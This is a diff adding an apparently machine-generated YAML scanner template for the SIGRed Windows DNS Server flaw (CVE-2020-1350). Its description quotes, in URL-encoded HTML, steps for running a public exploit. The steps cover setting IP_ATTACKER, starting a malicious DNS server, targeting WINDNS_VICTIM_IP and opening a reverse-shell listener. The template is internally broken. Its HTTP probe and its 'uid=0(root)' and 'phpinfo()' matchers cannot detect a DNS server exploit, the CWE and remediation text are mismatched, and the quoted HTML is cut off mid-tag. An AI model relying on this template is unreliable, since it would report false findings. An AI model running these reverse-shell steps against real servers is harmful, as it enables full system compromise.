@@ -1,0 +1,114 @@
+Id:
+VulnIde: 'vuln-Tss-5135'
+Name: 'DNS-Server远程代码执行漏洞(CVE-2020-1350)'
+CVEId: 'CVE-2020-1350'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/post/anatomy-of-an-exploit-rce-with-cve-2020-1350-sigred'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】DNS-Server远程代码执行漏洞(CVE-2020-1350)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EDNS-Server远程代码执行漏洞(CVE-2020-1350)%3C/h1%3E
+  %3Cp%3E关于此漏洞的详细信息：%3Ca href="https://www.graplsecurity.com/post/anatomy-of-an-exploit-rce-with-cve-2020-1350-sigred"%3Ehttps://www.graplsecurity.com/post/anatomy-of-an-exploit-rce-with-cve-2020-1350-sigred%3C/a%3E%3C/p%3E
+  %3Cp%3E漏洞利用：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Esudo python3 configure.py -ip IP_ATTACKER -p PORT_REVERSE_SHELL -hp PORT_APACHE_SERVER (default 80)
+  sudo python3 evildns.py
+  %3C/pre%3E
+  %3Cp%3E需要sudo监听UDP和TCP端口53%3C/p%3E
+  %3Cp%3E然后运行：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epython3 exploit.py -ip WINDNS_VICTIM_IP -d EVIL_DOMAIN
+  %3C/pre%3E
+  %3Cp%3E设置反弹shell的监听：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epython3 reverse_shell/server.py -p PORT_REVERSE_SHELL
+  %3C/pre%3E
+  %3Cp%3Epoc：%3Ca href="https://github.com/chompie1337/SIGRed_RCE_PoC"%3Ehttps://github.com/chompie1337/SIGRed_RCE_PoC%3C/a%3E%3C/p%3E
+  %3Cp%3Eref：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E%3Ca href="https://www.graplsecurity.com/po"%3Ehttps://www.graplsecurity.com/po%3C/a%3E ... ve-2020-1350-sigred%3C/li%3E
+  %3Cli%3E%3Ca href="https://github.com/chompie1337/SIGRed_RCE_PoC"%3Ehttps://github.com/chompie1337/SIGRed_RCE_PoC%3C/a%3E%3C/li%3E
+  %3Cli%3
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-7320）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107320
+  https://github.com/chompie1337/SIGRed_RCE_PoC
+  https://github.com/chompie1337/SIGRed_RCE_PoC%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: DNS-Server远程代码执行漏洞(CVE-2020-1350)
+    Description: |
+      【语料描述】DNS-Server远程代码执行漏洞(CVE-2020-1350)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EDNS-Server远程代码执行漏洞(CVE-2020-1350)%3C/h1%3E
+      %3Cp%3E关于此漏洞的详细信息：%3Ca href="https://www.graplsecurity.com/post/anatomy-of-an-exploit-rce-with-cve-2020-1350-sigred"%3Ehttps://www.graplsecurity.com/post/anatomy-of-an-exploit-rce-with-cve-2020-1350-sigred%3C/a%3E%3C/p%3E
+      %3Cp%3E漏洞利用：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Esudo python3 configure.py -ip IP_ATTACKER -p PORT_REVERSE_SHELL -hp PORT_APACHE_SERVER (default 80)
+      sudo python3 evildns.py
+      %3C/pre%3E
+      %3Cp%3E需要sudo监听UDP和TCP端口53%3C/p%3E
+      %3Cp%3E然后运行：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epython3 exploit.py -ip WINDNS_VICTIM_IP -d EVIL_DOMAIN
+      %3C/pre%3E
+      %3Cp%3E设置反弹shell的监听：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epython3 reverse_shell/server.py -p PORT_REVERSE_SHELL
+      %3C/pre%3E
+      %3Cp%3Epoc：%3Ca href="https://github.com/chompie1337/SIGRed_RCE_PoC"%3Ehttps://github.com/chompie1337/SIGRed_RCE_PoC%3C/a%3E%3C/p%3E
+      %3Cp%3Eref：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E%3Ca href="https://www.graplsecurity.com/po"%3Ehttps://www.graplsecurity.com/po%3C/a%3E ... ve-2020-1350-sigred%3C/li%3E
+      %3Cli%3E%3Ca href="https://github.com/chompie1337/SIGRed_RCE_PoC"%3Ehttps://github.com/chompie1337/SIGRed_RCE_PoC%3C/a%3E%3C/li%3E
+      %3Cli%3
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-7320）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-7320)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-7320). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
